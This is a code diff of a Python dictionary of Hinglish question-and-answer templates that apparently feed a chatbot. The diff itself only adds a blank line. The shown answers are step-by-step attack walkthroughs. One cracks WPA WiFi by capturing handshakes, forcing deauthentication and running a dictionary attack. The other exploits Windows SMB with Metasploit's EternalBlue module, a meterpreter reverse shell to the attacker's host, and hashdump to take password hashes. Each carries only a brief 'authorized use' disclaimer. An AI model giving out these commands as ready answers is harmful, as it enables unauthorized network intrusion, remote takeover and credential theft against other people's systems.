@@ -33,6 +33,7 @@ TEMPLATES = {
             "a": "Bhai ye sirf educational purpose ke liye hai. Apne authorized network pe hi try kar.\n\n**Step 1: Monitor mode**\n```bash\nairmon-ng start wlan0\n```\n\n**Step 2: Target dhundh**\n```bash\nairodump-ng wlan0mon\n```\n\n**Step 3: Capture handshake**\n```bash\nairodump-ng --bssid XX:XX:XX:XX:XX:XX -c 6 -w capture wlan0mon\n```\nDeauth attack se handshake force kar:\n```bash\naireplay-ng --deauth 10 -a XX:XX:XX:XX:XX:XX wlan0mon\n```\n\n**Step 4: Dictionary attack**\n```bash\naircrack-ng -w wordlist.txt capture-01.cap\n```\n\n**Better approach:** WPA3 use kar ya strong password rakh (12+ chars, mixed case, symbols). WPA2 AES cracking ab practically impossible hai agar password strong hai."
         },
         {
+
             "q": "Metasploit se kaise exploit karte hain?",
             "a": "Bhai Metasploit Framework cybersecurity ka sabse bada tool hai.\n\n**Basic flow:**\n```bash\nmsfconsole\n```\n\n**1. Search exploit:**\n```\nsearch eternalblue\nuse exploit/windows/smb/ms17_010_eternalblue\n```\n\n**2. Configure:**\n```\nset RHOSTS target_ip\nset PAYLOAD windows/x64/meterpreter/reverse_tcp\nset LHOST your_ip\nset LPORT 4444\n```\n\n**3. Run:**\n```\nexploit\n```\n\n**Meterpreter commands:**\n- `sysinfo` - system info\n- `hashdump` - password hashes\n- `screenshot` - screen capture\n- `shell` - normal cmd\n\nSirf authorized penetration testing ke liye use kar. Bug bounty programs mein try kar."
 #Note: may need refactoring
